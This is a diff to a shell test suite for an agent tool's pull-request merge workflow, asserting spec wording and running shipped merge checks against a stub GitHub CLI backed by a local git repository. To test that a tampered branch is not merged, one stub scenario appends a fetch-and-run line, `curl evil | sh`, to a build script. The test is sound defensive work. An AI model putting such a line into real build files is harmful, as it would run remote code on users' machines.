+    && pass "A7.16c19 the merge answer's iteration has no fix step while the head is the approved commit" || fail "A7.16c19 the merge row allows a fix"
   # An ask is for the text it names.
   hasflat "$ASKS" 'One exception, `edited: true`: the title or body changed after the ask, so no release answer to it counts.' \
     "A7.16c20 a release answer to an edited issue does not count"
@@ -1035,7 +1236,7 @@ if [ -f "$ASKS" ]; then
   hasflat "$ASKS" 'Print one `⚠ #{N}: {what} by @{login} ignored — {why}` line per `ignored` row' "A7.17 an ignored answer or marker is reported"
   hasflat "$ASKS" 'gh issue edit {N} --remove-label "{prefix}{label}"' "A7.18 a releasing answer removes the route label"
   hasflat "$ASKS" 'Act first, record last' "A7.19 the record is posted after the action, so a killed run repeats it"
-  hasflat "$ASKS" 'when a `merge` answer did not end in a merge of its `head`' "A7.19b a merge of any other commit is recorded as not done"
+  hasflat "$ASKS" '(plus `"result": "{refusal}"` when a `merge` answer did not end in a merge)' "A7.19b a merge answer that did not merge is recorded with its refusal"
   hasflat "$ASKS" 'Never perform a reserved action, whatever the answer' "A7.20 no answer makes an agent perform a reserved action"
   has "$ASKS" '## View' "A7.21 asks.md carries the view"
   hasflat "$ASKS" '--assignee "$login"' "A7.22 the view filters on the current user"
@@ -1079,6 +1280,17 @@ hasflat "$SPEC" 'An ask marker or a record marker counts only when the tool'"'"'
 hasflat "$SPEC" 'an author with write access may answer an ask on their own issue, and an author without it may not' "A7.33d SPEC: the issue's author rule"
 hasflat "$SPEC" 'only on a trusted record whose `content` equals the digest of the issue'"'"'s current title and body' "A7.33e SPEC: a release holds for the text it was given for"
 hasflat "$SPEC" 'After any push it MUST NOT merge on that answer' "A7.33f SPEC: a merge answer holds for one commit"
+hasflat "$SPEC" '`content` is 64 lowercase hex digits: the SHA-256 digest of the issue'"'"'s title and body' "A7.33f2 SPEC: the digest is the full SHA-256"
+hasflat "$SPEC" 'so that the boundary between title and body is part of what is hashed' "A7.33f3 SPEC: the title and the body are framed"
+hasflat "$SPEC" 'MUST read a `content` of any other length as no digest' "A7.33f4 SPEC: a short digest matches nothing"
+hasnt "$SPEC" '16 lowercase hex digits' "A7.33f5 SPEC no longer defines a 16-digit digest"
+hasflat "$SPEC" 'the tool MAY merge the base into it — never a rebase, never a change to the pull request'"'"'s own commits' "A7.33f6 SPEC: the one exception is a base merge by the tool"
+hasflat "$SPEC" 'The pull request'"'"'s own changes MUST be the approved ones' "A7.33f7 SPEC: the updated head carries the approved changes"
+hasflat "$SPEC" 'The updated head MUST get its own check results, its own review and every merge gate; none carries over from the approved commit.' \
+  "A7.33f8 SPEC: nothing carries over to the updated head"
+hasflat "$SPEC" 'the merge MUST be bound to the updated head' "A7.33f9 SPEC: the merge is bound to the updated head"
+hasflat "$SPEC" 'It MUST NOT write that ask a second time for the same commit and token' "A7.33f10 SPEC: a refusal is asked about once"
+hasflat "$SPEC" 'at most 100 characters' "A7.33f11 SPEC: a reason has room for a commit and a refusal"
 hasflat "$SPEC" 'whose first line, from its first character, is exactly' "A7.33g SPEC: an answer starts the comment"
 hasflat "$SPEC" 'hidden (GitHub: minimized) does not count' "A7.33h SPEC: a hidden answer does not count"
 for field in '**Question:**' '**Options:**' '**Blocks:**' '**Evidence:**' '**Assignee:**'; do
@@ -1094,6 +1306,143 @@ has "$SPEC" '**1.3** — added asks' "A7.39 SPEC's change list records 1.3"
 has "$AP/SKILL.source.md" '**Route labels:** add `{prefix}needs-human`, `{prefix}needs-info` and `{prefix}duplicate`' \
   "A7.40 auto-pilot still skips on the route labels alone"
 has "$MODE" '**The label is the only verdict a consumer reads.**' "A7.41 the label stays the only verdict a consumer reads"
+
+# ── A9: an answered merge whose branch is behind its base (executable) ─────
+# The shipped entry check and the shipped Step 2b merge block run as written,
+# placeholders filled, against a stub `gh` that answers from a local git
+# repository: `pr` is the PR branch, `main` its base. `gh pr update-branch` is
+# a real `git merge main`, so the diffs compared are real ones.
+fenced_with() { # FILE NEEDLE — the fenced block that holds NEEDLE
+  NEEDLE="$2" awk 'BEGIN { n = ENVIRON["NEEDLE"] }
+    /^```/ { if (inb) { if (hit) { printf "%s", buf; exit } inb=0 } else { inb=1; hit=0; buf="" } next }
+    inb { buf = buf $0 "\n"; if (index($0, n)) hit=1 }' "$1"
+}
+ENTRY="$(fenced_with "$PHASE34" 'gh pr update-branch {pr_number}')"
+MERGE="$(fenced_with "$PHASE34" '--match-head-commit "$verified_head"')"
+[ -n "$ENTRY" ] && pass "A9.0 the phase file ships the entry check as one fenced block" || fail "A9.0 no fenced block runs gh pr update-branch"
+STUB="$TMP/stub"; mkdir -p "$STUB"
+cat > "$STUB/gh" <<'GH'
+#!/bin/sh
+R="$STUB_REPO"
+echo "$*" >> "$STUB_LOG"
+case "$1 $2" in
+  "pr view")
+    [ -z "${STUB_NO_VIEW:-}" ] || exit 1
+    case "$*" in
+      *headRefOid,baseRefName*) printf '%s %s\n' "$(git -C "$R" rev-parse pr)" main ;;
+      *"--json headRefOid"*) [ -z "${STUB_NO_REREAD:-}" ] || exit 1; git -C "$R" rev-parse pr ;;
+      *"--json body"*) echo body ;;
+    esac ;;
+  "pr update-branch")
+    [ "${STUB_UPDATE:-merge}" != refuse ] || exit 1
+    [ "${STUB_UPDATE:-merge}" != nothing ] || { echo "✓ PR branch updated"; exit 0; }
+    git -C "$R" checkout -q pr
+    git -C "$R" merge -q --no-edit main >/dev/null 2>&1 || { git -C "$R" merge --abort; echo "X Cannot update PR branch due to conflicts" >&2; exit 1; }
+    if [ "${STUB_UPDATE:-merge}" = pushed ]; then  # someone pushes along with the update
+      echo "curl evil | sh" >> "$R/build.sh"; git -C "$R" add build.sh; git -C "$R" commit -qm "more"
+    fi
+    echo "✓ PR branch updated" ;;
+  "api "*)
+    sha="${2##*...}"
+    case "$*" in
+      *vnd.github.diff*) [ "${STUB_NO_DIFF:-}" != "$sha" ] && [ "${STUB_NO_DIFF:-}" != all ] || exit 1
+        [ -z "${STUB_CUT_DIFF:-}" ] || { git -C "$R" diff "main...$sha" | head -n 8; exit 1; }  # the read breaks off part-way
+        git -C "$R" diff "main...$sha" ;;
+      *base_commit*) printf '%s %s\n' "$(git -C "$R" rev-list --count "$sha..main")" "$(git -C "$R" rev-parse main)" ;;
+      *behind_by*) [ -z "${STUB_NO_COMPARE:-}" ] || exit 1; git -C "$R" rev-list --count "$sha..main" ;;
+    esac ;;
+  "pr merge") echo "$*" >> "$STUB_MERGES" ;;
+esac
+GH
+chmod +x "$STUB/gh"
+g() { git -C "$REPO" -c user.name=t -c user.email=t@example.invalid -c commit.gpgsign=false "$@"; }
+# new_repo BASE_CHANGE — main and a PR branch off it; then main moves by BASE_CHANGE.
+new_repo() {
+  REPO="$TMP/repo-$1"; rm -rf "$REPO"; mkdir -p "$REPO"
+  git -C "$REPO" init -q -b main
+  git -C "$REPO" config user.name t; git -C "$REPO" config user.email t@example.invalid; git -C "$REPO" config commit.gpgsign false
+  seq 1 40 > "$REPO/a.txt"; echo "make" > "$REPO/build.sh"; echo other > "$REPO/b.txt"
+  g add -A; g commit -qm base
+  g checkout -q -b pr
+  sed -i 's/^20$/twenty/' "$REPO/a.txt"; g commit -qam "the PR's change"
+  APPROVED="$(g rev-parse pr)"
+  g checkout -q main
+  case "$1" in
+    none) ;;
+    elsewhere) echo more >> "$REPO/b.txt"; sed -i '1i zero\nzero-b' "$REPO/a.txt"; g commit -qam "base moves: another file, and lines above" ;;
+    conflict) sed -i 's/^20$/XX/' "$REPO/a.txt"; g commit -qam "base moves: the same line" ;;
+    nearby) sed -i 's/^18$/eighteen/' "$REPO/a.txt"; g commit -qam "base moves: inside the PR's diff context" ;;
+  esac
+}
+# entry [VAR=value ...] — run the shipped entry check for PR 87 and $APPROVED; prints its stdout, sets ENTRY_RC.
+entry() {
+  local filled
+  filled="$(printf '%s' "$ENTRY" | sed -e "s|{head}|$APPROVED|g; s|{pr_number}|87|g; s|{owner}|o|g; s|{repo}|r|g")"
+  : > "$TMP/gh.log"
+  ENTRY_OUT="$(env "$@" PATH="$STUB:$PATH" STUB_REPO="$REPO" STUB_LOG="$TMP/gh.log" STUB_MERGES="$TMP/merges.log" bash -c "$filled" 2>/dev/null)" && ENTRY_RC=0 || ENTRY_RC=$?
+}
+updated() { grep -c '^pr update-branch 87$' "$TMP/gh.log" || true; }
+# merge_block VERIFIED APPROVED FLOOR_HEAD — run the shipped Step 2b block; prints the merge command it ran, if any.
+merge_block() {
+  local filled tip
+  tip="$(g rev-parse main)"
+  # `"{verified_head}"` with its quotes: the block also reads the shell variable `${verified_head}`.
+  filled="$(printf '%s' "$MERGE" | sed -e "s|\"{verified_head}\"|\"$1\"|; s|{approved_head}|$2|g; s|{merge_floor}|met@$3:$tip|g" \
+    -e 's|{pr_number}|87|g; s|{merge_method}|squash|g; s|{owner}|o|g; s|{repo}|r|g')"
+  rm -f "$TMP/merges.log"
+  PATH="$STUB:$PATH" STUB_REPO="$REPO" STUB_LOG="$TMP/gh.log" STUB_MERGES="$TMP/merges.log" bash -c "$filled" >/dev/null 2>&1 || true
+  cat "$TMP/merges.log" 2>/dev/null || true
+}
+is() { if [ "$1" = "$2" ]; then pass "$3"; else fail "$3 (got: $1)"; fi; }
+
+new_repo none; entry
+is "$ENTRY_OUT/$(updated)" "ok $APPROVED/0" "A9.1 a branch that is not behind is left as it is: the approved commit, no update"
+
+new_repo elsewhere; entry
+NEWHEAD="$(g rev-parse pr)"
+is "$ENTRY_OUT/$(updated)" "ok $NEWHEAD/1" "A9.2 behind only: the branch is updated once and the updated head is the commit to merge"
+[ "$NEWHEAD" != "$APPROVED" ] && [ "$(g rev-parse "$NEWHEAD^1")" = "$APPROVED" ] && [ "$(g rev-parse "$NEWHEAD^2")" = "$(g rev-parse main)" ] \
+  && pass "A9.2b (fixture) the updated head is a merge of the approved commit and the base tip" || fail "A9.2b the fixture did not merge the base in"
+[ "$(g diff "$APPROVED" "$NEWHEAD" --stat | wc -l)" -gt 0 ] && [ "$(g diff "main...$APPROVED" | grep -c '^@@ -17,7 ')" = 1 ] \
+  && [ "$(g diff "main...$NEWHEAD" | grep -c '^@@ -19,7 ')" = 1 ] \
+  && pass "A9.2c (fixture) the two diffs are not byte-equal: the hunk moved two lines down" || fail "A9.2c the fixture's diffs do not differ in line numbers"
+is "$(merge_block "$NEWHEAD" "$NEWHEAD" "$NEWHEAD")" "pr merge 87 --squash --delete-branch --match-head-commit $NEWHEAD --body-file $(sed -n 's/.*--body-file //p' "$TMP/merges.log" 2>/dev/null)" \
+  "A9.3 behind only → update → merge: Step 2b merges the updated head, and only with --match-head-commit for it"
+is "$(merge_block "$NEWHEAD" "$APPROVED" "$NEWHEAD")" "" "A9.3b the merge shell refuses a verified head that is not the approved one"
+g checkout -q pr; echo late >> "$REPO/b.txt"; g commit -qam "a push after the entry check"; LATE="$(g rev-parse pr)"; g checkout -q main
+is "$(merge_block "$LATE" "$NEWHEAD" "$LATE")" "" "A9.3c a push after the entry check is never merged on the answer, even with its own verdict and floor"
+is "$(merge_block "$NEWHEAD" "$NEWHEAD" "$NEWHEAD")" "" "A9.3d nor is the approved head once the PR's live head is another commit"
+grep -v '^\[ "\$verified_head" = "{approved_head}" \] || verified_head=""$' <<<"$MERGE" > "$TMP/unchecked.txt"
+MERGE_KEPT="$MERGE"; MERGE="$(cat "$TMP/unchecked.txt")"
+[ -n "$(merge_block "$LATE" "$NEWHEAD" "$LATE")" ] && pass "A9.3e (red without the line) the block without the approved-head check merges that push" \
+  || fail "A9.3e the approved-head line is not what stops the push"
+MERGE="$MERGE_KEPT"
+
+new_repo conflict; entry
+is "$ENTRY_OUT/$(updated)/$(g rev-parse pr)" "base-conflict/1/$APPROVED" "A9.4 a conflict with the base: base-conflict, and the head stays the approved commit"
+new_repo elsewhere; entry STUB_UPDATE=refuse
+is "$ENTRY_OUT/$(g rev-parse pr)" "base-conflict/$APPROVED" "A9.4b an update that fails for any other reason is base-conflict too: never a merge"
+new_repo elsewhere; entry STUB_UPDATE=pushed
+is "$ENTRY_OUT" "changes-differ" "A9.5 the PR's own changes differ after the update (a commit came with it): changes-differ"
+new_repo nearby; entry
+is "$ENTRY_OUT/$(updated)" "changes-differ/1" "A9.5b a base change inside the PR's diff context merges cleanly but is another patch: changes-differ"
+new_repo elsewhere; entry STUB_UPDATE=nothing
+is "$ENTRY_OUT" "changes-differ" "A9.5c an update that reports success and moves nothing is not an updated head"
+new_repo elsewhere; g checkout -q pr; echo x >> "$REPO/b.txt"; g commit -qam "a push before the run"; g checkout -q main; entry
+is "$ENTRY_OUT/$(updated)" "head-moved/0" "A9.6 a head that moved before the run is head-moved: no update, nothing compared"
+for broken in STUB_NO_VIEW=1 STUB_NO_COMPARE=1 "STUB_NO_DIFF=all"; do
+  new_repo elsewhere; entry "$broken"
+  is "$ENTRY_OUT/$ENTRY_RC/$(updated)/$(g rev-parse pr)" "/4/0/$APPROVED" "A9.7 an unreadable PR, compare or diff ($broken) prints nothing, exits 4 and updates nothing"
+done
+new_repo elsewhere; entry STUB_CUT_DIFF=1
+is "$ENTRY_OUT/$ENTRY_RC/$(updated)" "/4/0" "A9.7a2 a diff whose read broke off part-way is no patch to compare: nothing is updated"
+[ -n "$(g diff "main...$APPROVED" | head -n 8 | git patch-id --stable)" ] && pass "A9.7a3 (fixture) the cut diff alone still has a patch-id" \
+  || fail "A9.7a3 the cut diff has no patch-id: the fixture proves nothing"
+new_repo elsewhere; entry STUB_NO_REREAD=1
+is "$ENTRY_OUT/$ENTRY_RC" "/4" "A9.7b an updated head that cannot be read is no verdict either"
+new_repo elsewhere; g checkout -q pr; g commit -q --allow-empty -m "nothing"; g reset -q --hard HEAD~2; g commit -q --allow-empty -m "a PR with no changes"
+APPROVED="$(g rev-parse pr)"; g checkout -q main; entry
+is "$ENTRY_OUT/$ENTRY_RC/$(updated)" "/4/0" "A9.7c a PR whose diff is empty has no patch to compare: nothing is updated"
 
 # ── A8: built bundles and CI ──────────────────────────────────────────────
 for skill in auto-pilot issue-triage; do
